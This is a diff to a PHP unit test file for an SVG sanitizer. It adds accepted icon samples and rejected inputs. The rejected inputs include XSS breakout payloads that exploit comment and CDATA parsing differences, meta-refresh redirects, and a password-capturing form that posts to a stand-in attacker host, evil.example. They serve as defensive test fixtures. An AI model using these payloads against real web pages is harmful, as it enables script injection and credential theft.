@@ -35,6 +35,17 @@ final class SvgSanitizerTest extends UnitTestCase {
       'animation of non-reference attributes is allowed' => [
         '<svg xmlns="http://www.w3.org/2000/svg"><circle r="4"><animate attributeName="opacity" values="0;1" dur="1s"/></circle></svg>',
       ],
+      // Never rendered: core's `svg` extractor only serializes the root
+      // element's children.
+      'comment and XML declaration before the root element' => [
+        '<?xml version="1.0" encoding="UTF-8"?><!-- @license ISC --><svg xmlns="http://www.w3.org/2000/svg"><path d="M0 0h24"/></svg>',
+      ],
+      'text in title and desc' => [
+        '<svg xmlns="http://www.w3.org/2000/svg"><title>Star &lt;b&gt;</title><desc>A five-pointed star.</desc><path d="M0 0h24"/></svg>',
+      ],
+      'filter primitives and gradients' => [
+        '<svg xmlns="http://www.w3.org/2000/svg"><defs><filter id="f"><feGaussianBlur stdDeviation="1"/><feOffset dx="1"/></filter><radialGradient id="r"><stop offset="0"/></radialGradient></defs><g filter="url(#f)"><circle r="4" fill="url(#r)"/></g></svg>',
+      ],
     ];
   }
 
@@ -47,6 +58,7 @@ final class SvgSanitizerTest extends UnitTestCase {
     return [
       'not well-formed XML' => ['<svg><'],
       'root element is not svg' => ['<html xmlns="http://www.w3.org/1999/xhtml"></html>'],
+      'root svg element without the SVG namespace' => ['<svg><path d="M0 0h24"/></svg>'],
       'script element' => ['<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>'],
       'script element with mixed case' => ['<svg xmlns="http://www.w3.org/2000/svg"><ScRiPt>alert(1)</ScRiPt></svg>'],
       'foreignObject element' => ['<svg xmlns="http://www.w3.org/2000/svg"><foreignObject><div>x</div></foreignObject></svg>'],
@@ -87,6 +99,23 @@ final class SvgSanitizerTest extends UnitTestCase {
       // unremarkable.
       'style element hiding the host page' => ['<svg xmlns="http://www.w3.org/2000/svg"><style>body { display: none }</style><rect/></svg>'],
       'style element overlaying the host page' => ['<svg xmlns="http://www.w3.org/2000/svg"><style>.cls-1 { position: fixed; inset: 0; z-index: 9999 }</style><rect class="cls-1"/></svg>'],
+      // The XML parser sees one comment, while the HTML parser ends the
+      // comment at `<!-->` and creates a live `<img>`.
+      'comment breakout' => ['<svg xmlns="http://www.w3.org/2000/svg"><g><!--><img src=x onerror=alert(1)>--></g></svg>'],
+      'comment directly inside the root element' => ['<svg xmlns="http://www.w3.org/2000/svg"><!-- Generator: x --><path d="M0 0h24"/></svg>'],
+      // After the `<p/>` breakout tag, the HTML parser treats `<![CDATA[` as a
+      // bogus comment that ends at the first `>`.
+      'CDATA after a breakout element' => ['<svg xmlns="http://www.w3.org/2000/svg"><g><p/><![CDATA[><img src=x onerror=alert(1)>]]></g></svg>'],
+      'CDATA in an XHTML element inside desc' => ['<svg xmlns="http://www.w3.org/2000/svg"><desc><div xmlns="http://www.w3.org/1999/xhtml"><![CDATA[><img src=x onerror=alert(1)>]]></div></desc></svg>'],
+      'XHTML meta refresh inside desc' => ['<svg xmlns="http://www.w3.org/2000/svg"><desc><meta xmlns="http://www.w3.org/1999/xhtml" http-equiv="refresh" content="0;url=https://evil.example/"/></desc></svg>'],
+      'SVG element inside desc' => ['<svg xmlns="http://www.w3.org/2000/svg"><desc><image width="1"/></desc></svg>'],
+      'meta refresh breakout element' => ['<svg xmlns="http://www.w3.org/2000/svg"><meta http-equiv="refresh" content="0;url=https://evil.example/"/><path d="M0 0h24"/></svg>'],
+      'img srcset breakout element' => ['<svg xmlns="http://www.w3.org/2000/svg"><img srcset="https://evil.example/t.png"/></svg>'],
+      'form action breakout element' => ['<svg xmlns="http://www.w3.org/2000/svg"><p/><form action="https://evil.example/c" method="post"><input type="password" name="p"/></form></svg>'],
+      'font color breakout element' => ['<svg xmlns="http://www.w3.org/2000/svg"><font color="red"><text>x</text></font></svg>'],
+      'element outside the SVG namespace' => ['<svg xmlns="http://www.w3.org/2000/svg"><path xmlns="http://example.com/ns" d="M0 0h24"/></svg>'],
+      'prefixed SVG element' => ['<svg xmlns="http://www.w3.org/2000/svg" xmlns:s="http://www.w3.org/2000/svg"><s:path d="M0 0h24"/></svg>'],
+      'font-face element' => ['<svg xmlns="http://www.w3.org/2000/svg"><font-face font-family="x"/></svg>'],
     ];
   }
 
@@ -98,6 +127,19 @@ final class SvgSanitizerTest extends UnitTestCase {
     self::assertCount(1, $reasons);
     self::assertStringContainsString('not scoped to the icon', $reasons[0]);
     self::assertStringContainsString('presentation attributes', $reasons[0]);
+  }
+
+  /**
+   * Tests that rejections an SVG optimizer fixes say how to fix them.
+   */
+  public function testNonSvgContentRejectionIsExplained(): void {
+    $reasons = SvgSanitizer::validate('<svg xmlns="http://www.w3.org/2000/svg"><!-- x --><p/></svg>');
+    self::assertCount(2, $reasons);
+    self::assertStringContainsString('comments', $reasons[0]);
+    self::assertStringContainsString('<p>', $reasons[1]);
+    foreach ($reasons as $reason) {
+      self::assertStringContainsString('SVGO', $reason);
+    }
   }
 
   /**
